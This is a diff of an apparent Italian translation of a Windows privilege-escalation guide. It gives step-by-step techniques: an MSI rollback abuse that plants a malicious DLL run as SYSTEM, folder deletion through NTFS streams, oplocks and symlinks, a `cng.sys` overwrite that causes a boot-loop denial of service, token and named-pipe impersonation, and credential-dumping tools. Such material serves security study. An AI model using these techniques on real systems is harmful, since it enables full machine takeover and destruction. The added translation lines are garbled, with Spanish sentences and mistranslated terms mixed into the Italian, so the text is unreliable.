+Microsoft ha corretto il problema impedendo a `CMsiTransaction::SetEEUIDirectoryAndFilter` di chiamare `ScheduleFileOrFolderDelete` quando è abilitato il nuovo feature gate. La chiamata COM può ancora restituire esito positivo, ma il percorso controllato dall’attaccante non viene più inserito in `TempPackages`. Installa gli aggiornamenti di sicurezza di Windows dell’aprile 2025, invece di usare l’esito positivo del metodo come verifica dell’applicazione della patch.<sup>[[41]](#references)[[42]](#references)</sup>
 
-La tecnica riepilogata è la seguente:
+La tecnica riassunta è la seguente:
 
-1. **Fase 1 – Preparazione dell’hijack (lasciare vuota `C:\Config.Msi`)**
+1. **Fase 1 – Preparazione del dirottamento (lasciare `C:\Config.Msi` vuota)**
 
-- Passaggio 1: installare l’MSI
-    - Crea un `.msi` che installa un file innocuo (ad es. `dummy.txt`) in una cartella scrivibile (`TARGETDIR`).
-    - Contrassegna l’installer come **"UAC Compliant"**, in modo che un **utente non amministratore** possa eseguirlo.
-    - Mantieni aperto un **handle** al file dopo l’installazione.
+- Passaggio 1: installare il file MSI
+    - Creare un file `.msi` che installi un file innocuo (ad es. `dummy.txt`) in una cartella scrivibile (`TARGETDIR`).
+    - Contrassegnare il programma di installazione come **"Conforme a UAC"**, così che un **utente non amministratore** possa eseguirlo.
+    - Mantenere aperto un **handle** sul file dopo l'installazione.
 
 - Passaggio 2: avviare la disinstallazione
-    - Disinstalla lo stesso `.msi`.
+    - Disinstallare lo stesso file `.msi`.
     - Il processo di disinstallazione inizia a spostare i file in `C:\Config.Msi` e a rinominarli in file `.rbf` (backup di rollback).
-    - **Controlla l’handle aperto** usando `GetFinalPathNameByHandle` per rilevare quando il file diventa `C:\Config.Msi\<random>.rbf`.
+    - **Interrogare l'handle del file aperto** usando `GetFinalPathNameByHandle` per rilevare quando il file diventa `C:\Config.Msi\<random>.rbf`.
 
 - Passaggio 3: sincronizzazione personalizzata
-    - L’`.msi` include un’**azione personalizzata di disinstallazione (`SyncOnRbfWritten`)** che:
+    - Il file `.msi` include un'**azione di disinstallazione personalizzata (`SyncOnRbfWritten`)** che:
         - Segnala quando il file `.rbf` è stato scritto.
-        - Poi **attende** un altro evento prima di proseguire con la disinstallazione.
+        - Quindi **attende** un altro evento prima di proseguire con la disinstallazione.
 
-- Passaggio 4: impedire l’eliminazione del file `.rbf`
-    - Quando ricevi il segnale, **apri il file `.rbf`** senza `FILE_SHARE_DELETE` — questo **ne impedisce l’eliminazione**.
-    - Poi **invia il segnale di risposta**, così la disinstallazione può terminare.
-    - Windows Installer non riesce a eliminare il file `.rbf` e, poiché non può eliminare tutti i contenuti, **`C:\Config.Msi` non viene rimossa**.
+- Passaggio 4: impedire l'eliminazione del file `.rbf`
+    - Quando viene segnalato, **aprire il file `.rbf`** senza `FILE_SHARE_DELETE` — questo **ne impedisce l'eliminazione**.
+    - Quindi **inviare un segnale di risposta** per consentire il completamento della disinstallazione.
+    - Windows Installer non riesce a eliminare il file `.rbf` e, non potendone eliminare tutti i contenuti, **`C:\Config.Msi` non viene rimossa**.
 
 - Passaggio 5: eliminare manualmente il file `.rbf`
-    - Tu, l’attaccante, elimini manualmente il file `.rbf`.
-    - Ora **`C:\Config.Msi` è vuota**, pronta per essere dirottata.
+    - L'utente (attaccante) elimina manualmente il file `.rbf`.
+    - A questo punto **`C:\Config.Msi` è vuota**, pronta per essere dirottata.
 
-> A questo punto, **attiva la vulnerabilità di eliminazione arbitraria di cartelle con privilegi SYSTEM** per eliminare `C:\Config.Msi`.
+> A questo punto, **attivare la vulnerabilità che consente l'eliminazione arbitraria di cartelle a livello SYSTEM** per eliminare `C:\Config.Msi`.
 
 2. **Fase 2 – Sostituzione degli script di rollback con script malevoli**
 
 - Passaggio 6: ricreare `C:\Config.Msi` con ACL deboli
-    - Ricrea la cartella `C:\Config.Msi`.
-    - Imposta **DACL deboli** (ad es. Everyone:F) e **mantieni aperto un handle** con `WRITE_DAC`.
+    - Ricreare autonomamente la cartella `C:\Config.Msi`.
+    - Imposta **ACL deboli** (ad es. Everyone:F) e **mantieni aperto un handle** con `WRITE_DAC`.
 
-- Passaggio 7: eseguire un’altra installazione
-    - Installa di nuovo l’`.msi`, con:
+- Passaggio 7: esegui un'altra installazione
+    - Installa di nuovo il file `.msi` con:
         - `TARGETDIR`: percorso scrivibile.
-        - `ERROROUT`: una variabile che causa un errore forzato.
-    - Questa installazione verrà usata per attivare di nuovo il **rollback**, che legge `.rbs` e `.rbf`.
+        - `ERROROUT`: una variabile che provoca un errore forzato.
+    - Questa installazione verrà usata per attivare di nuovo il **rollback** , che legge `.rbs` e `.rbf`.
 
-- Passaggio 8: monitorare la comparsa del file `.rbs`
-    - Usa `ReadDirectoryChangesW` per monitorare `C:\Config.Msi` finché non compare un nuovo `.rbs`.
-    - Acquisiscine il nome.
+- Passaggio 8: monitora la comparsa di `.rbs`
+    - Usa `ReadDirectoryChangesW` per monitorare `C:\Config.Msi` finché non compare un nuovo file `.rbs`.
+    - Acquisiscine il nome file.
 
-- Passaggio 9: sincronizzarsi prima del rollback
-    - L’`.msi` contiene un’**azione personalizzata di installazione (`SyncBeforeRollback`)** che:
+- Passaggio 9: sincronizza prima del rollback
+    - Il file `.msi` contiene un'**azione di installazione personalizzata (`SyncBeforeRollback`)** che:
         - Segnala un evento quando viene creato il file `.rbs`.
-        - Poi **attende** prima di proseguire.
+        - Quindi **attende** prima di proseguire.
 
-- Passaggio 10: riapplicare le ACL deboli
-    - Dopo aver ricevuto l’evento `.rbs created`:
-        - Windows Installer **riapplica ACL più restrittive** a `C:\Config.Msi`.
-        - Ma, poiché hai ancora un handle con `WRITE_DAC`, puoi **riapplicare le ACL deboli**.
+- Passaggio 10: riapplica ACL deboli
+    - Dopo aver ricevuto l'evento `.rbs created`:
+        - Windows Installer **riapplica ACL robuste** a `C:\Config.Msi`.
+        - Ma, poiché hai ancora un handle con `WRITE_DAC`, puoi **riapplicare ACL deboli** .
 
-> Le ACL vengono **applicate solo all’apertura dell’handle**, quindi puoi ancora scrivere nella cartella.
+> Le ACL vengono **applicate solo all'apertura dell'handle**, quindi puoi ancora scrivere nella cartella.
 
-- Passaggio 11: inserire file `.rbs` e `.rbf` falsi
-    - Sovrascrivi il file `.rbs` con uno **script di rollback falso** che indica a Windows di:
-        - Ripristinare il tuo file `.rbf` (DLL malevola) in un **percorso privilegiato** (ad es. `C:\Program Files\Common Files\microsoft shared\ink\HID.DLL`).
-    - Inserisci il tuo `.rbf` falso contenente una **DLL payload malevola con privilegi SYSTEM**.
+- Passaggio 11: inserisci file `.rbs` e `.rbf` falsi
+    - Sovrascrivi il file `.rbs` con uno **script di rollback falso** che ordina a Windows di:
+        - Ripristinare il tuo file `.rbf` (DLL malevola) in un **percorso con privilegi elevati** (ad es. `C:\Program Files\Common Files\microsoft shared\ink\HID.DLL`).
+    - Inserire il tuo file `.rbf` falso, contenente una **DLL malevola con payload a livello SYSTEM**.
 
-- Passaggio 12: attivare il rollback
-    - Invia il segnale di sincronizzazione, così l’installer riprende.
-    - È configurata un’**azione personalizzata di tipo 19 (`ErrorOut`)** per **causare intenzionalmente un errore nell’installazione** in un punto noto.
-    - Questo avvia il **rollback**.
+- Passaggio 12: attiva il rollback
+    - Segnala l'evento di sincronizzazione affinché il programma di installazione riprenda.
+    - Un’**azione personalizzata di tipo 19 (`ErrorOut`)** è configurata per **causare intenzionalmente il fallimento dell’installazione** in un punto preciso.
+    - Questo fa **iniziare il rollback**.
 
-- Passaggio 13: SYSTEM installa la tua DLL
+- Passaggio 13: SYSTEM installa la DLL
     - Windows Installer:
-        - Legge il tuo `.rbs` malevolo.
+        - Legge il tuo file `.rbs` malevolo.
         - Copia la tua DLL `.rbf` nella posizione di destinazione.
-    - Ora hai la tua **DLL malevola in un percorso da cui viene caricata da SYSTEM**.
+    - Ora hai la tua **DLL malevola in un percorso caricato da SYSTEM**.
 
-- Passaggio finale: eseguire codice come SYSTEM
-    - Esegui un **binario auto-elevato** attendibile (ad es. `osk.exe`) che carica la DLL di cui hai dirottato il caricamento.
-    - **Boom**: il tuo codice viene eseguito **come SYSTEM**.
+- Ultimo passaggio: eseguire codice come SYSTEM
+    - Esegui un **binario attendibile con elevazione automatica** (ad es. `osk.exe`) che carica la DLL di cui hai dirottato il caricamento.
+    - **Ed ecco il risultato**: il tuo codice viene eseguito **come SYSTEM**.
 
 
-### Dall’eliminazione/spostamento/rinomina arbitrari di file all’EoP SYSTEM
+### <span class="translation-source-anchor" id="from-arbitrary-file-deletemoverename-to-system-eop"></span>Dall’eliminazione/spostamento/ridenominazione di file arbitrari all’EoP come SYSTEM
 
-La tecnica principale basata sul rollback di MSI (quella precedente) presuppone che tu possa eliminare **un’intera cartella** (ad es. `C:\Config.Msi`). Ma se la tua vulnerabilità consente solo l’**eliminazione arbitraria di file**?
+La tecnica principale di rollback MSI (quella precedente) presuppone che tu possa eliminare un’**intera cartella** (ad es. `C:\Config.Msi`). Ma cosa succede se la tua vulnerabilità consente solo l’**eliminazione arbitraria di file** ?
 
-Potresti sfruttare gli **internals di NTFS**: ogni cartella ha uno stream di dati alternativo nascosto chiamato:
+Potresti sfruttare gli **interni di NTFS**: ogni cartella ha un flusso di dati alternativo nascosto chiamato:
 
 ```
 C:\SomeFolder::$INDEX_ALLOCATION
 ```
 
-Questo stream memorizza i **metadati dell’indice** della cartella.
+Questo flusso memorizza i **metadati dell’indice** della cartella.
 
-Quindi, se **elimini lo stream `::$INDEX_ALLOCATION`** di una cartella, NTFS **rimuove l’intera cartella** dal filesystem.
+Quindi, se **elimini il flusso `::$INDEX_ALLOCATION`** di una cartella, NTFS **rimuove l’intera cartella** dal file system.
 
-Puoi farlo usando API standard per l’eliminazione dei file, ad esempio:
+Puoi farlo usando le API standard per l’eliminazione di file, come:
 ```c
 DeleteFileW(L"C:\\Config.Msi::$INDEX_ALLOCATION");
 ```
 
-> Anche se stai chiamando un'API per eliminare un *file*, questa **elimina la cartella stessa**.
+> Anche se chiami un’API per eliminare un *file* , questa **elimina la cartella stessa**.
 
-### Dall'eliminazione dei contenuti di una cartella a SYSTEM EoP
-E se la tua primitive non ti consente di eliminare file/cartelle arbitrari, ma **consente di eliminare i *contenuti* di una cartella controllata dall'attaccante**?
+### <span class="translation-source-anchor" id="from-folder-contents-delete-to-system-eop"></span>Dall’eliminazione del contenuto di una cartella all’EoP come SYSTEM
+E se il tuo primitivo non ti consentisse di eliminare file o cartelle arbitrari, ma **consentisse di eliminare il *contenuto* di una cartella controllata dall’aggressore**?
 
-1. Step 1: Configura una cartella e un file esca
+1. Passaggio 1: prepara una cartella e un file esca
 - Crea: `C:\temp\folder1`
 - Al suo interno: `C:\temp\folder1\file1.txt`
 
-2. Step 2: Imposta un **oplock** su `file1.txt`
-- L'oplock **mette in pausa l'esecuzione** quando un processo privilegiato tenta di eliminare `file1.txt`.
+2. Passaggio 2: applica un **oplock** a `file1.txt`
+- L’oplock **sospende l’esecuzione** quando un processo con privilegi tenta di eliminare `file1.txt`.
 
 ```c
 // pseudo-code
@@ -2465,84 +2467,84 @@ RequestOplock("C:\\temp\\folder1\\file1.txt");
 WaitForDeleteToTriggerOplock();
 ```
 
-3. Step 3: Attiva il processo SYSTEM (ad es., `SilentCleanup`)
-- Questo processo esegue la scansione delle cartelle (ad es., `%TEMP%`) e prova a eliminarne il contenuto.
-- Quando raggiunge `file1.txt`, **l'oplock scatta** e passa il controllo al tuo callback.
+3. Passaggio 3: attiva un processo SYSTEM (ad es., `SilentCleanup`)
+- Questo processo esegue la scansione delle cartelle (ad es., `%TEMP%`) e tenta di eliminarne il contenuto.
+- Quando raggiunge `file1.txt`, si attiva l'**oplock** e passa il controllo alla callback.
 
-4. Step 4: All'interno dell'oplock callback: reindirizza l'eliminazione
+4. Passaggio 4: all'interno della callback dell'oplock – reindirizza l'eliminazione
 
-- Opzione A: Sposta `file1.txt` altrove
-    - In questo modo svuoti `folder1` senza interrompere l'oplock.
-    - Non eliminare direttamente `file1.txt`: rilasceresti l'oplock prematuramente.
+- Opzione A: sposta `file1.txt` altrove
+    - In questo modo si svuota `folder1` senza interrompere l'oplock.
+    - Non eliminare direttamente `file1.txt`: l'oplock verrebbe rilasciato prematuramente.
 
-- Opzione B: Converti `folder1` in una **junction**:
+- Opzione B: converti `folder1` in una **junction**:
 
 ```bash
 # folder1 is now a junction to \RPC Control (non-filesystem namespace)
 mklink /J C:\temp\folder1 \\?\GLOBALROOT\RPC Control
 ```
 
-- Opzione C: Crea un **symlink** in `\RPC Control`:
+- Opzione C: crea un **collegamento simbolico** in `\RPC Control`:
 ```bash
 # Make file1.txt point to a sensitive folder stream
 CreateSymlink("\\RPC Control\\file1.txt", "C:\\Config.Msi::$INDEX_ALLOCATION")
 ```
 
-> Questo punta allo stream interno di NTFS che memorizza i metadati della cartella: eliminarlo comporta l’eliminazione della cartella.
+> In questo modo si prende di mira il flusso interno NTFS che contiene i metadati della cartella: eliminarlo significa eliminare la cartella.
 
-5. Step 5: Rilascia l’oplock
-- Il processo SYSTEM continua e prova a eliminare `file1.txt`.
-- Ma ora, a causa della junction + symlink, sta effettivamente eliminando:
+5. Passaggio 5: rilascia l'oplock
+- Il processo SYSTEM continua e tenta di eliminare `file1.txt`.
+- Ma ora, a causa della junction e del collegamento simbolico, sta eliminando in realtà:
 ```
 C:\Config.Msi::$INDEX_ALLOCATION
 ```
 
-**Risultato**: `C:\Config.Msi` viene eliminata da SYSTEM.
+**Risultato**: SYSTEM elimina `C:\Config.Msi`.
 
-### Dalla creazione di una cartella arbitraria al DoS permanente
+### <span class="translation-source-anchor" id="from-arbitrary-folder-create-to-permanent-dos"></span>Dalla creazione di cartelle arbitrarie al DoS permanente
 
-Sfrutta una primitiva che consente di **creare una cartella arbitraria come SYSTEM/admin**, anche se **non puoi scrivere file** o **impostare permessi deboli**.
+Sfrutta una primitiva che consente di **creare una cartella arbitraria come SYSTEM/amministratore** , anche se **non puoi scrivere file** o **impostare autorizzazioni permissive**.
 
 Crea una **cartella** (non un file) con il nome di un **driver Windows critico**, ad es.:
 ```
 C:\Windows\System32\cng.sys
 ```
 
-- Questo percorso corrisponde normalmente al driver kernel-mode `cng.sys`.
-- Se lo **si crea prima come cartella**, Windows non riesce a caricare il driver effettivo all'avvio.
-- A quel punto, Windows prova a caricare `cng.sys` durante l'avvio.
-- Rileva la cartella, **non riesce a individuare il driver effettivo** e **si arresta in modo anomalo o blocca l'avvio**.
-- **Non c'è alcun fallback** e **non è possibile ripristinare il sistema** senza interventi esterni (ad es. riparazione dell'avvio o accesso al disco).
+- Questo percorso corrisponde normalmente al driver in modalità kernel `cng.sys`.
+- Se **la crei in anticipo come cartella**, Windows non riuscirà a caricare il driver effettivo all'avvio.
+- A quel punto, Windows tenta di caricare `cng.sys` durante l'avvio.
+- Rileva la cartella, **non riesce a individuare il driver effettivo** e **si arresta in modo anomalo o interrompe l'avvio**.
+- **Non esiste alcun ripiego** né **alcuna procedura di ripristino** senza un intervento esterno (ad es., riparazione dell'avvio o accesso al disco).
 
-### Dai percorsi privilegiati di log/backup + symlink OM alla sovrascrittura arbitraria di file / DoS all'avvio
+### <span class="translation-source-anchor" id="from-privileged-logbackup-paths--om-symlinks-to-arbitrary-file-overwrite--boot-dos"></span>Da percorsi privilegiati per log/backup e collegamenti simbolici OM alla sovrascrittura di file arbitrari / DoS all'avvio
 
-Quando un **servizio privilegiato** scrive log/esportazioni in un percorso letto da una **configurazione scrivibile**, reindirizza quel percorso con **symlink di Object Manager + mount point NTFS** per trasformare la scrittura privilegiata in una sovrascrittura arbitraria (anche **senza** SeCreateSymbolicLinkPrivilege).<sup>[[15]](#references)</sup>
+Quando un **servizio con privilegi elevati** scrive log/esportazioni in un percorso letto da una **configurazione modificabile**, reindirizza quel percorso con **collegamenti simbolici di Object Manager + punti di montaggio NTFS** per trasformare la scrittura privilegiata in una sovrascrittura arbitraria (anche **senza** SeCreateSymbolicLinkPrivilege).<sup>[[15]](#references)</sup>
 
 **Requisiti**
-- La configurazione che memorizza il percorso di destinazione è scrivibile dall'attaccante (ad es. `%ProgramData%\...\.ini`).
-- Possibilità di creare un mount point verso `\RPC Control` e un symlink di file OM (James Forshaw [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools)).<sup>[[16]](#references)[[17]](#references)</sup>
-- Un'operazione privilegiata che scrive in quel percorso (log, esportazione, report).
+- Il file di configurazione che memorizza il percorso di destinazione è scrivibile dall'autore dell'attacco (ad es. `%ProgramData%\...\.ini`).
+- Possibilità di creare un punto di montaggio in `\RPC Control` e un collegamento simbolico a un file OM (i [symboliclink-testing-tools](https://github.com/googleprojectzero/symboliclink-testing-tools) di James Forshaw).<sup>[[16]](#references)[[17]](#references)</sup>
+- Un'operazione con privilegi che scrive in quel percorso (log, esportazione, report).
 
 **Esempio di catena**
-1. Leggi la configurazione per recuperare la destinazione del log privilegiato, ad es. `SMSLogFile=C:\users\iconics_user\AppData\Local\Temp\logs\log.txt` in `C:\ProgramData\ICONICS\IcoSetup64.ini`.
-2. Reindirizza il percorso senza privilegi di amministratore:
+1. Leggere il file di configurazione per recuperare la destinazione dei log con privilegi, ad es. `SMSLogFile=C:\users\iconics_user\AppData\Local\Temp\logs\log.txt` in `C:\ProgramData\ICONICS\IcoSetup64.ini`.
+2. Reindirizzare il percorso senza privilegi di amministratore:
 ```cmd
 mkdir C:\users\iconics_user\AppData\Local\Temp\logs
 CreateMountPoint C:\users\iconics_user\AppData\Local\Temp\logs \RPC Control
 CreateSymlink "\\RPC Control\\log.txt" "\\??\\C:\\Windows\\System32\\cng.sys"
 ```
-3. Attendi che il componente con privilegi scriva il log (ad es., un admin avvia l’azione «invia SMS di prova»). La scrittura finisce ora in `C:\Windows\System32\cng.sys`.
-4. Esamina il target sovrascritto (con un parser hex/PE) per confermare la corruzione; il riavvio forza Windows a caricare il percorso del driver manomesso → **DoS con boot loop**. Questo vale anche per qualsiasi file protetto che un servizio con privilegi aprirà in scrittura.
+3. Attendere che il componente con privilegi scriva il log (ad es., un amministratore attiva «invia SMS di prova»). La scrittura finirà in `C:\Windows\System32\cng.sys`.
+4. Esaminare il file di destinazione sovrascritto (con un parser esadecimale/PE) per confermare il danneggiamento; il riavvio forza Windows a caricare il driver manomesso → **DoS con ciclo di avvio infinito**. Questo approccio si applica anche a qualsiasi file protetto che un servizio con privilegi apra in scrittura.
 
-> `cng.sys` viene normalmente caricato da `C:\Windows\System32\drivers\cng.sys`, ma se esiste una copia in `C:\Windows\System32\cng.sys`, questa potrebbe essere tentata per prima, rendendola un sink affidabile per dati corrotti.
+> Normalmente `cng.sys` viene caricato da `C:\Windows\System32\drivers\cng.sys`, ma se esiste una copia in `C:\Windows\System32\cng.sys`, potrebbe essere caricata per prima, rendendola una destinazione affidabile per un DoS causato da dati danneggiati.
 
 
 
-## **Da High Integrity a SYSTEM**
+## <span class="translation-source-anchor" id="from-high-integrity-to-system"></span>**Da integrità elevata a SYSTEM**
 
-### **Nuovo servizio**
+### <span class="translation-source-anchor" id="new-service"></span>**Nuovo servizio**
 
-Se stai già eseguendo un processo High Integrity, il **percorso verso SYSTEM** può essere semplice: basta **creare ed eseguire un nuovo servizio**.
+Se il processo è già in esecuzione con integrità elevata, il **percorso verso SYSTEM** può essere semplice: basta **creare ed eseguire un nuovo servizio**:
 
 ```
 sc create newservicename binPath= "C:\windows\system32\notepad.exe"
@@ -2550,89 +2552,89 @@ sc start newservicename
 ```
 
 > [!TIP]
-> Quando crei un binario di servizio, assicurati che sia un servizio valido o che il binario esegua rapidamente le azioni necessarie, perché verrà terminato dopo 20 secondi se non è un servizio valido.
+> Quando si crea il binario di un servizio, assicurarsi che sia un servizio valido oppure che il binario esegua rapidamente le azioni necessarie, perché verrà terminato dopo 20 secondi se non è un servizio valido.
 
 ### AlwaysInstallElevated
 
-Da un processo con High Integrity puoi provare ad **abilitare le voci di registro AlwaysInstallElevated** e a **installare** una reverse shell usando un wrapper _**.msi**_.\
-[Qui trovi maggiori informazioni sulle chiavi di registro coinvolte e su come installare un pacchetto _.msi_.](#alwaysinstallelevated)
+Da un processo con integrità elevata, si può provare ad **abilitare le voci del Registro di sistema AlwaysInstallElevated** e a **installare** una shell inversa usando un wrapper _**.msi**_ .\
+[Qui trovi maggiori informazioni sulle chiavi del Registro di sistema coinvolte e su come installare un pacchetto _.msi_ .](#alwaysinstallelevated)
 
-### High + SeImpersonate privilege to System
+### <span class="translation-source-anchor" id="high--seimpersonate-privilege-to-system"></span>Da High Integrity + privilegio SeImpersonate a System
 
-**Puoi** [**trovare il codice qui**](seimpersonate-from-high-to-system.md)**.**
+**Puoi** [**trovare qui il codice**](seimpersonate-from-high-to-system.md).
 
-### From SeDebug + SeImpersonate to Full Token privileges
+### <span class="translation-source-anchor" id="from-sedebug--seimpersonate-to-full-token-privileges"></span>Da SeDebug + SeImpersonate ai privilegi di token completi
 
-Se disponi di questi privilegi per i token (probabilmente li troverai in un processo già con High Integrity), potrai **aprire quasi qualsiasi processo** (esclusi quelli protetti) con il privilegio SeDebug, **copiare il token** del processo e creare un **processo arbitrario con quel token**.\
-Questa tecnica consiste in genere nel **selezionare un processo qualsiasi in esecuzione come SYSTEM con tutti i privilegi del token** (_sì, puoi trovare processi SYSTEM che non dispongono di tutti i privilegi del token_).\
-**Puoi trovare un** [**esempio di codice che esegue la tecnica descritta qui**](sedebug-+-seimpersonate-copy-token.md)**.**
+Se disponi di questi privilegi del token (probabilmente li troverai in un processo già con integrità elevata), il privilegio SeDebug ti consentirà di **aprire quasi tutti i processi** (tranne quelli protetti), **copiare il token** del processo e creare un **processo arbitrario con quel token**.\
+Con questa tecnica, di solito si **seleziona un processo qualsiasi in esecuzione come SYSTEM con tutti i privilegi del token** (_sì, è possibile trovare processi SYSTEM che non dispongono di tutti i privilegi del token_).\
+**Puoi trovare un** [**esempio di codice che implementa la tecnica proposta qui**](sedebug-+-seimpersonate-copy-token.md).
 
-### **Named Pipes**
+### <span class="translation-source-anchor" id="named-pipes"></span>**Tubazioni denominate**
 
-Questa tecnica viene usata da meterpreter per effettuare l'escalation in `getsystem`. Consiste nel **creare una pipe e poi creare/abusare di un servizio per scriverci**. Il **server** che ha creato la pipe usando il privilegio **`SeImpersonate`** potrà quindi **impersonare il token** del client della pipe (il servizio), ottenendo i privilegi SYSTEM.\
-Se vuoi [**saperne di più sulle named pipe, leggi questo**](#named-pipe-client-impersonation).\
-Se vuoi leggere un esempio di [**come passare da High Integrity a System usando le named pipe, leggi questo**](from-high-integrity-to-system-with-name-pipes.md).
+Meterpreter emplea esta técnica para escalar privilegios en `getsystem`. La tecnica consiste nel **creare una pipe e poi creare/abusare di un servizio affinché scriva su quella pipe**. Quindi, il **server** che ha creato la pipe utilizzando il privilegio **`SeImpersonate`** potrà **impersonare il token** del client della pipe (il servizio), ottenendo privilegi SYSTEM.\
+Se vuoi [**approfondire le pipe denominate, dovresti leggere questo**](#named-pipe-client-impersonation).\
+Se vuoi leggere un esempio di [**come passare da integrità elevata a System usando pipe denominate, leggi questo**](from-high-integrity-to-system-with-name-pipes.md).
 
-### Dll Hijacking
+### <span class="translation-source-anchor" id="dll-hijacking"></span>Secuestro de DLL
 
-Se riesci a **dirottare una dll** che viene **caricata** da un **processo** in esecuzione come **SYSTEM**, potrai eseguire codice arbitrario con quei permessi. Dll Hijacking è quindi utile anche per questo tipo di escalation dei privilegi; inoltre, è **molto più facile da ottenere da un processo con High Integrity**, poiché avrà **permessi di scrittura** sulle cartelle usate per caricare le dll.\
-**Puoi** [**saperne di più sul Dll hijacking qui**](dll-hijacking/index.html)**.**
+Si consigues **secuestrar una DLL** que esté siendo **cargada** por un **proceso** que se ejecuta como **SYSTEM** , podrás ejecutar código arbitrario con esos permisos. Pertanto, il DLL hijacking è utile anche per questo tipo di escalation dei privilegi e, inoltre, è **molto più facile da ottenere da un processo a elevata integrità** , poiché avrà **permessi di scrittura** sulle cartelle utilizzate per caricare le DLL.\
+**Puoi** [**scoprire di più sul dirottamento delle DLL qui**](dll-hijacking/index.html).
 
-### **From Administrator or Network Service to System**
+### <span class="translation-source-anchor" id="from-administrator-or-network-service-to-system"></span>**De Administrador o Servicio de red a System**
 
 - [https://github.com/sailay1996/RpcSsImpersonator](https://github.com/sailay1996/RpcSsImpersonator)
 - [https://decoder.cloud/2020/05/04/from-network-service-to-system/](https://decoder.cloud/2020/05/04/from-network-service-to-system/)
 - [https://github.com/decoder-it/NetworkServiceExploit](https://github.com/decoder-it/NetworkServiceExploit)
 
-### From LOCAL SERVICE or NETWORK SERVICE to full privs
+### <span class="translation-source-anchor" id="from-local-service-or-network-service-to-full-privs"></span>De SERVICIO LOCAL o SERVICIO DE RED a privilegios completos
 
-**Leggi:** [**https://github.com/itm4n/FullPowers**](https://github.com/itm4n/FullPowers)
+**Leer:** [**https://github.com/itm4n/FullPowers**](https://github.com/itm4n/FullPowers)
 
-## More help
+## <span class="translation-source-anchor" id="more-help"></span>Más ayuda
 
-[Binari impacket statici](https://github.com/ropnop/impacket_static_binaries)
+[Binarios estáticos de Impacket](https://github.com/ropnop/impacket_static_binaries)
 
-## Useful tools
+## <span class="translation-source-anchor" id="useful-tools"></span>Herramientas útiles
 
-**Miglior tool per cercare vettori di escalation dei privilegi locali su Windows:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
+**La mejor herramienta para buscar vectores de escalada de privilegios locales en Windows:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
 
-**PS**
+**PowerShell**
 
 [**PrivescCheck**](https://github.com/itm4n/PrivescCheck)\
-[**PowerSploit-Privesc(PowerUP)**](https://github.com/PowerShellMafia/PowerSploit) **-- Controlla le configurazioni errate e i file sensibili (**[**controlla qui**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**). Rilevato.**\
-[**JAWS**](https://github.com/411Hall/JAWS) **-- Controlla alcune possibili configurazioni errate e raccoglie informazioni (**[**controlla qui**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**).**\
-[**privesc** ](https://github.com/enjoiz/Privesc)**-- Controlla le configurazioni errate**\
-[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) **-- Estrae le informazioni delle sessioni salvate di PuTTY, WinSCP, SuperPuTTY, FileZilla e RDP. Usa -Thorough in locale.**\
-[**Invoke-WCMDump**](https://github.com/peewpw/Invoke-WCMDump) **-- Estrae le credenziali da Credential Manager. Rilevato.**\
-[**DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray) **-- Esegue uno spray delle password raccolte nel dominio**\
-[**Inveigh**](https://github.com/Kevin-Robertson/Inveigh) **-- Inveigh è un tool PowerShell per spoofing ADIDNS/LLMNR/mDNS e man-in-the-middle.**\
-[**WindowsEnum**](https://github.com/absolomb/WindowsEnum/blob/master/WindowsEnum.ps1) **-- Enumerazione di base di Windows per privesc**\
-[~~**Sherlock**~~](https://github.com/rasta-mouse/Sherlock) **~~**~~ -- Cerca vulnerabilità di privesc note (DEPRECATED, sostituito da Watson)\
-[~~**WINspect**~~](https://github.com/A-mIn3/WINspect) -- Controlli locali **(Sono necessari i diritti di Admin)**
+[**PowerSploit-Privesc(PowerUP)**](https://github.com/PowerShellMafia/PowerSploit) **-- Verifica la presenza di configurazioni errate e file sensibili (**[**controlla qui**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**). Rilevato.**\
+[**JAWS**](https://github.com/411Hall/JAWS) **-- Verifica alcune possibili configurazioni errate e raccogli informazioni (**[**consulta qui**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**).**\
+[**privesc** ](https://github.com/enjoiz/Privesc)**-- Busca configuraciones incorrectas**\
+[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) **-- Extrae información de sesiones guardadas de PuTTY, WinSCP, SuperPuTTY, FileZilla y RDP. Usa -Thorough en local.**\
+[**Invoke-WCMDump**](https://github.com/peewpw/Invoke-WCMDump) **-- Extrae credenciales del Administrador de credenciales. Detectado.**\
+[**DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray) **-- Spraya le password raccolte nel dominio**\
+[**Inveigh**](https://github.com/Kevin-Robertson/Inveigh) **-- Inveigh è uno strumento PowerShell per lo spoofing di ADIDNS/LLMNR/mDNS e gli attacchi man-in-the-middle.**\
+[**WindowsEnum**](https://github.com/absolomb/WindowsEnum/blob/master/WindowsEnum.ps1) **-- Enumerazione di base di Windows per l'escalation dei privilegi**\
+[~~**Sherlock**~~](https://github.com/rasta-mouse/Sherlock) **~~**~~ -- Cerca le vulnerabilità note per l'escalation dei privilegi (DEPRECATO, sostituito da Watson)\
+[~~**WINspect**~~](https://github.com/A-mIn3/WINspect) -- Controlli locali **(richiede i privilegi di amministratore)**
 
-**Exe**
+**Eseguibile**
 
-[**Watson**](https://github.com/rasta-mouse/Watson) -- Cerca vulnerabilità di privesc note (deve essere compilato con VisualStudio) ([**precompilato**](https://github.com/carlospolop/winPE/tree/master/binaries/watson))\
-[**SeatBelt**](https://github.com/GhostPack/Seatbelt) -- Enumera l'host cercando configurazioni errate (è più un tool per raccogliere informazioni che per privesc) (deve essere compilato) **(**[**precompilato**](https://github.com/carlospolop/winPE/tree/master/binaries/seatbelt)**)**\
-[**LaZagne**](https://github.com/AlessandroZ/LaZagne) **-- Estrae le credenziali da numerosi software (exe precompilato su GitHub)**\
-[**SharpUP**](https://github.com/GhostPack/SharpUp) **-- Port di PowerUp in C#**\
